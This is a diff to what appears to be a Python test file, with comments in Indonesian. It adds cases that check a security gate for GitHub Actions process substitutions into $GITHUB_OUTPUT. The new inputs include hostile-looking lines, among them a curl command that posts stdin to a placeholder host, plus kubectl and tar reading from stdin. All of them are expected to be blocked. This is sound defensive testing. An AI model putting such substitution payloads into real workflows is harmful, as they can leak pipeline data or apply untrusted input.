@@ -8241,6 +8241,18 @@ def _bagian_akhir(tmp):
                         '> >(7z x -si -tswf -so; cat >> "$GITHUB_OUTPUT")',
                         '7z x -si -tswf menguras stdin: gerbang gagal (Audit 3092)', False)
 
+    skenario_substitusi(tmp, 'sub3093',
+                        '> >(tar -x -f /dev/stdin; cat >> "$GITHUB_OUTPUT")',
+                        'tar -f /dev/stdin = stdin: gerbang gagal (Audit 3093)', False)
+
+    skenario_substitusi(tmp, 'sub3093b',
+                        '> >(kubectl apply -f /proc/self/fd/0; cat >> "$GITHUB_OUTPUT")',
+                        'kubectl -f /proc/self/fd/0 = stdin: gerbang gagal (Audit 3093)', False)
+
+    skenario_substitusi(tmp, 'sub3093c',
+                        '> >(curl -d @/dev/stdin https://contoh.invalid; cat >> "$GITHUB_OUTPUT")',
+                        'curl -d @/dev/stdin = stdin: gerbang gagal (Audit 3093)', False)
+
     skenario_substitusi(tmp, 'sub3065b',
                         '> >(7z x -si -so; cat >> "$GITHUB_OUTPUT")',
                         '7z x -si tanpa -t mati sebelum membaca: gerbang lolos (Audit 3065)', True)
